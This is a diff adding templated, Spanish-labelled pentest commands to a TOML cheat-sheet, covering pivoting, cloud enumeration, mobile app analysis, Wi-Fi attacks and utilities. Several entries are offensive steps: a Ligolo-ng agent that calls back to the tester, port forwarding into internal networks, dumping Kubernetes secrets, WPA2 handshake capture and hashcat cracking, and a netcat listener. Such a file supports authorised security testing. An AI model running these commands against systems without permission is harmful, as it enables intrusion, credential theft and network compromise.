+nombre = "Ligolo-ng: agente"
+categoria = "Pivoting"
+comando = '''./agent -connect {{lhost}}:{{lport}} -ignore-cert'''
+
+[[comando]]
+nombre = "sshuttle: red completa"
+categoria = "Pivoting"
+comando = '''sshuttle -r {{usuario}}@{{ip}} {{red:10.0.0.0/24}}'''
+
+[[comando]]
+nombre = "proxychains: Nmap por SOCKS"
+categoria = "Pivoting"
+comando = '''proxychains -q nmap -sT -Pn -n --top-ports 100 {{ip}}'''
+
+[[comando]]
+nombre = "socat: reenviar un puerto"
+categoria = "Pivoting"
+comando = '''socat TCP-LISTEN:{{lport}},fork,reuseaddr TCP:{{ip}}:{{puerto}}'''
+
+[[comando]]
+nombre = "netsh: reenviar un puerto"
+categoria = "Pivoting"
+comando = '''netsh interface portproxy add v4tov4 listenport={{lport}} listenaddress=0.0.0.0 connectport={{puerto}} connectaddress={{ip}}'''
+
+[[comando]]
+nombre = "AWS: identidad actual"
+categoria = "Nube"
+comando = '''aws sts get-caller-identity'''
+
+[[comando]]
+nombre = "AWS: listar un bucket sin credenciales"
+categoria = "Nube"
+comando = '''aws s3 ls s3://{{bucket}} --no-sign-request'''
+
+[[comando]]
+nombre = "AWS: permisos del usuario"
+categoria = "Nube"
+comando = '''aws iam list-attached-user-policies --user-name {{usuario}}'''
+
+[[comando]]
+nombre = "Azure: cuenta y suscripciones"
+categoria = "Nube"
+comando = '''az account list --output table'''
+
+[[comando]]
+nombre = "Azure: recursos visibles"
+categoria = "Nube"
+comando = '''az resource list --output table'''
+
+[[comando]]
+nombre = "Google Cloud: identidad y proyectos"
+categoria = "Nube"
+comando = '''gcloud auth list; gcloud projects list'''
+
+[[comando]]
+nombre = "ScoutSuite: auditoría de AWS"
+categoria = "Nube"
+comando = '''scout aws --report-dir scout'''
+
+[[comando]]
+nombre = "Prowler: auditoría de AWS"
+categoria = "Nube"
+comando = '''prowler aws -M html csv'''
+
+[[comando]]
+nombre = "kubectl: qué puedo hacer"
+categoria = "Nube"
+comando = '''kubectl auth can-i --list'''
+
+[[comando]]
+nombre = "kubectl: secretos de todos los espacios"
+categoria = "Nube"
+comando = '''kubectl get secrets -A'''
+
+[[comando]]
+nombre = "Trivy: vulnerabilidades de una imagen"
+categoria = "Nube"
+comando = '''trivy image {{imagen}}'''
+
+[[comando]]
+nombre = "Docker: contenedores y montajes"
+categoria = "Nube"
+comando = '''docker ps -a; docker inspect -f '{{.Name}} {{.HostConfig.Privileged}} {{.Mounts}}' $(docker ps -q)'''
+
+[[comando]]
+nombre = "adb: paquetes instalados"
+categoria = "Móvil"
+comando = '''adb shell pm list packages -3'''
+
+[[comando]]
+nombre = "adb: extraer un APK"
+categoria = "Móvil"
+comando = '''adb shell pm path {{paquete}} | cut -d: -f2 | tr -d '\r' | xargs -I{} adb pull {}'''
+
+[[comando]]
+nombre = "adb: proxy hacia Burp"
+categoria = "Móvil"
+comando = '''adb shell settings put global http_proxy {{lhost}}:8080'''
+
+[[comando]]
+nombre = "adb: quitar el proxy"
+categoria = "Móvil"
+comando = '''adb shell settings put global http_proxy :0'''
+
+[[comando]]
+nombre = "adb: registro de una app"
+categoria = "Móvil"
+comando = '''adb logcat --pid=$(adb shell pidof -s {{paquete}})'''
+
+[[comando]]
+nombre = "apktool: desempaquetar"
+categoria = "Móvil"
+comando = '''apktool d {{archivo:app.apk}} -o app'''
+
+[[comando]]
+nombre = "jadx: decompilar"
+categoria = "Móvil"
+comando = '''jadx -d codigo {{archivo:app.apk}}'''
+
+[[comando]]
+nombre = "Frida: procesos del dispositivo"
+categoria = "Móvil"
+comando = '''frida-ps -Uai'''
+
+[[comando]]
+nombre = "objection: explorar una app"
+categoria = "Móvil"
+comando = '''objection -g {{paquete}} explore'''
+
+[[comando]]
+nombre = "apksigner: verificar la firma"
+categoria = "Móvil"
+comando = '''apksigner verify --print-certs -v {{archivo:app.apk}}'''
+
+[[comando]]
+nombre = "airmon-ng: modo monitor"
+categoria = "Wi-Fi"
+comando = '''sudo airmon-ng start {{interfaz:wlan0}}'''
+
+[[comando]]
+nombre = "airodump-ng: ver redes"
+categoria = "Wi-Fi"
+comando = '''sudo airodump-ng {{interfaz:wlan0mon}}'''
+
+[[comando]]
+nombre = "airodump-ng: capturar un handshake"
+categoria = "Wi-Fi"
+comando = '''sudo airodump-ng -c {{canal:6}} --bssid {{bssid}} -w captura {{interfaz:wlan0mon}}'''
+
+[[comando]]
+nombre = "hcxpcapngtool: pasar a Hashcat"
+categoria = "Wi-Fi"
+comando = '''hcxpcapngtool -o wifi.hc22000 captura-01.cap'''
+
+[[comando]]
+nombre = "Hashcat: WPA2"
+categoria = "Wi-Fi"
+comando = '''hashcat -m 22000 wifi.hc22000 {{wordlist}}'''
+
+[[comando]]
+nombre = "SSH: túnel SOCKS"
+categoria = "Utilidades"
+comando = '''ssh -N -D 1080 {{usuario}}@{{ip}}'''
+
+[[comando]]
+nombre = "Servidor HTTP temporal"
+categoria = "Utilidades"
+comando = '''python3 -m http.server {{lport}} --bind {{lhost}}'''
+
+[[comando]]
+nombre = "Escucha con netcat"
+categoria = "Utilidades"
+comando = '''nc -lvnp {{lport}}'''
+
+[[comando]]
+nombre = "Hash SHA-256 de evidencias"
+categoria = "Utilidades"
+comando = '''find . -type f -not -name SHA256SUMS -exec sha256sum {} + > SHA256SUMS'''
+
+[[comando]]
+nombre = "tcpdump: capturar un host"
+categoria = "Utilidades"
+comando = '''sudo tcpdump -i {{interfaz:any}} host {{ip}} -w captura.pcap'''
+
+[[comando]]
+nombre = "tshark: peticiones HTTP"
+categoria = "Utilidades"
+comando = '''tshark -r captura.pcap -Y http.request -T fields -e ip.dst -e http.host -e http.request.uri'''
+
+[[comando]]
+nombre = "SSH: crear una clave"
+categoria = "Utilidades"
+comando = '''ssh-keygen -t ed25519 -f clave_{{dominio}} -N '''''
+
+[[comando]]
+nombre = "SearchSploit: buscar un programa"
+categoria = "Utilidades"
+comando = '''searchsploit {{programa}}'''
+
+[[comando]]
+nombre = "Binwalk: extraer un firmware"
+categoria = "Utilidades"
+comando = '''binwalk -e {{archivo}}'''
+
+[[comando]]
+nombre = "ExifTool: metadatos"
+categoria = "Utilidades"
+comando = '''exiftool -a -G1 {{archivo}}'''
+
+[[comando]]
+nombre = "Metasploit: buscar un módulo"
+categoria = "Utilidades"
+comando = '''msfconsole -q -x "search {{programa}}"'''
+
+[[comando]]
+nombre = "tmux: sesión con registro"
+categoria = "Utilidades"
+comando = '''tmux new -s {{sesion:pentest}} \; pipe-pane -o 'cat >> tmux.log''''
+
+[[comando]]
+nombre = "script: grabar la terminal"
+categoria = "Utilidades"
+comando = '''script -a sesion_$(date +%F).log'''
+
+[[comando]]
+nombre = "jq: aplanar un JSON"
+categoria = "Utilidades"
+comando = '''jq -r 'paths(scalars) as $p | "\($p | join(".")) = \(getpath($p))"' {{archivo:datos.json}}'''
